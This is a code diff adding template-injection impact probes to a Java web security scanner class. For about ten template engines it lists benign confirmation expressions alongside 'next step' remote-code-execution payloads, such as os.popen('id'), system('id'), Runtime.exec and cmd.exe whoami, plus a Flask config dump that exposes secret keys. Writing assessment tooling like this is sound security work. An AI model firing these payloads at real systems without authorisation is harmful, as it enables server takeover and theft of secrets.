@@ -202,4 +202,77 @@ public final class Ssti {
         }
         return null;
     }
+
+    /** A read-only expression that proves access beyond plain string/number handling (the step before code execution). */
+    public record ImpactProbe(String label, String expr, Pattern expect, String meaning, String nextStep) {}
+
+    /** What an impact probe showed. */
+    public record Impact(String label, String payload, String output, String meaning, String nextStep) {}
+
+    /** Impact probes for a fingerprinted engine (engine names as returned by {@link #fingerprints}). Nothing here runs commands. */
+    public static List<ImpactProbe> impactProbes(String engine) {
+        String e = engine == null ? "" : engine;
+        List<ImpactProbe> l = new ArrayList<>();
+        Pattern ver = Pattern.compile("^v?\\d+\\.\\d+[0-9A-Za-z._+-]*$");
+        if (e.startsWith("Jinja2")) {
+            l.add(new ImpactProbe("Python object model reachable", "{{''.__class__.__mro__[1].__name__}}", Pattern.compile("^object$"),
+                    "the template can walk Python's object graph (''.__class__.__mro__), the standard route to os.popen",
+                    "{{ cycler.__init__.__globals__.os.popen('id').read() }}"));
+            l.add(new ImpactProbe("Flask config object exposed", "{{config.__class__.__name__}}", Pattern.compile("^Config$"),
+                    "the Flask config (SECRET_KEY, database URLs) is readable with {{config.items()}}",
+                    "{{ config.items() }}"));
+        } else if (e.startsWith("Twig")) {
+            l.add(new ImpactProbe("PHP constants readable", "{{constant('PHP_VERSION')}}", ver,
+                    "the template can read PHP constants; Twig's filter/map callbacks then reach PHP functions",
+                    "{{ ['id']|filter('system') }}"));
+        } else if (e.startsWith("Nunjucks")) {
+            l.add(new ImpactProbe("JavaScript Function constructor reachable", "{{range.constructor('return process.version')()}}", ver,
+                    "arbitrary JavaScript runs on the server through the Function constructor",
+                    "{{ range.constructor(\"return global.process.mainModule.require('child_process').execSync('id')\")() }}"));
+        } else if (e.startsWith("FreeMarker")) {
+            l.add(new ImpactProbe("?new built-in allows Java object construction",
+                    "${\"freemarker.template.utility.ObjectConstructor\"?new()(\"java.lang.String\",\"ttnewok\")}", Pattern.compile("^ttnewok$"),
+                    "the ?new built-in is not restricted, so freemarker.template.utility.Execute is reachable",
+                    "${\"freemarker.template.utility.Execute\"?new()(\"id\")}"));
+            l.add(new ImpactProbe("FreeMarker version disclosed", "${.version}", ver, "engine version (choose matching sandbox escapes)", ""));
+        } else if (e.startsWith("Mako")) {
+            l.add(new ImpactProbe("Python imports allowed", "${__import__('sys').version.split()[0]}", ver,
+                    "arbitrary Python modules can be imported (os, subprocess)", "${__import__('os').popen('id').read()}"));
+        } else if (e.startsWith("Java EL")) {
+            l.add(new ImpactProbe("Java classes reachable (T() / EL)", "${T(java.lang.System).getProperty('java.version')}", ver,
+                    "static Java methods are callable from the expression, so java.lang.Runtime is reachable",
+                    "${T(java.lang.Runtime).getRuntime().exec('id')}"));
+        } else if (e.startsWith("Ruby") || e.startsWith("ERB")) {
+            String open = e.startsWith("ERB") ? "<%= " : "#{", close = e.startsWith("ERB") ? " %>" : "}";
+            l.add(new ImpactProbe("Ruby constants readable", open + "RUBY_VERSION" + close, ver,
+                    "arbitrary Ruby is evaluated (Kernel methods such as ` and system are available)", open + "`id`" + close));
+        } else if (e.startsWith("Pug") || e.startsWith("EJS")) {
+            String open = e.startsWith("EJS") ? "<%= " : "#{", close = e.startsWith("EJS") ? " %>" : "}";
+            l.add(new ImpactProbe("Node.js process object reachable", open + "process.version" + close, ver,
+                    "server-side JavaScript runs with access to process (child_process via process.mainModule.require)",
+                    open + "process.mainModule.require('child_process').execSync('id')" + close));
+        } else if (e.startsWith("Smarty")) {
+            l.add(new ImpactProbe("Smarty version and PHP constants readable", "{$smarty.version}", ver,
+                    "Smarty tags are evaluated; unless the security policy is on, PHP functions are callable", "{system('id')}"));
+        } else if (e.startsWith("Razor")) {
+            l.add(new ImpactProbe(".NET runtime reachable", "@(System.Environment.Version)", ver,
+                    "arbitrary C# is compiled and run", "@System.Diagnostics.Process.Start(\"cmd.exe\",\"/c whoami\")"));
+        }
+        return l;
+    }
+
+    /** Sends the engine's impact probes between unique markers and keeps the ones whose output matches. */
+    public static List<Impact> impact(Function<String, String> send, String baselineBody, String engine) {
+        List<Impact> out = new ArrayList<>();
+        for (ImpactProbe p : impactProbes(engine)) {
+            String a = "tq" + Text.rand(5).replaceAll("[0-9]", "q"), b = "tz" + Text.rand(5).replaceAll("[0-9]", "q");
+            String payload = a + p.expr() + b;
+            String body = send.apply(payload);
+            if (body == null || baselineBody.contains(a)) continue;
+            Matcher m = Pattern.compile(Pattern.quote(a) + "(.{1,120}?)" + Pattern.quote(b), Pattern.DOTALL).matcher(body);
+            if (m.find() && p.expect().matcher(m.group(1).trim()).find() && !m.group(1).contains(p.expr()))
+                out.add(new Impact(p.label(), payload, m.group(1).trim(), p.meaning(), p.nextStep()));
+        }
+        return out;
+    }
 }
